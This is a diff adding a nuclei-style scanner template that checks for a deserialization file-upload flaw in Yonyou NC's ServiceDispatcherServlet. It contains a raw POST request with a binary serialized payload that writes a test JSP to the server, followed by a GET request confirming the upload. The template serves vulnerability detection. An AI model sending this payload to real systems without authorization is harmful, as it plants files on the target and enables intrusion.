@@ -1,0 +1,33 @@
+id: yonyou-nc-dispatcher-fileupload
+name: Yonyou NC ServiceDispatcher Servlet - Arbitrary File Upload
+author: SleepingBag945
+severity: critical
+description: Yonyou NC ServiceDispatcherServlet deserialization file upload vulnerability.
+tags:
+- yonyou
+- intrusive
+- fileupload
+- vuln
+- nuclei
+references:
+- https://github.com/lal0ne/vulnerability/blob/c0985107adfd91d85fbd76d9a8acf8fbfa98ed41/YonyouNC/ncDecode/README.md
+info:
+  cwe-id: CWE-502
+  imported-from: nuclei
+requests:
+- raw:
+  - "POST /ServiceDispatcherServlet HTTP/1.1\nContent-Type: application/data\nHost: {{Host}}\nAccept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2\n\n\0\0\x01\\rq�\x03�Σbc/n�\x19�:���}l�A�w.��\x10��C�Ǻ���y\t���l��nVS1�\f���\n:����H\05�p(�D\fAt.>�Y�S��ʢ��V�b�\x02��R�ф�uV�\\ug��@��P*�H�MjOG7yT+��\a)s��\t<k��&k�/\x15�m\x14k��)pYD�.��cF9���$p2�ю\x03B+���\x01�Q�\rК\x1D��~�v�3f�\x02N�\vp\x06�m�ps�G+DO�43�\n�7X��:��I�\f��7���\a�\x18-5�F}��\b\eG�\x7F`N����~fZ+]k\x04�L����nH)0L-u\n\n\x14\0�\x0F�v\x11���w��y�D�\fU�M��m'������\x7F�ɶ`�õ+v�{:\v��O��}(Q���\r\x04��\x14�X弽��t�Z�\b\x18�"
+  - 'GET /ncupload/n2d19a.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code_1 == 200
+    - status_code_2 == 200 && contains(body_2,'just_a_test')
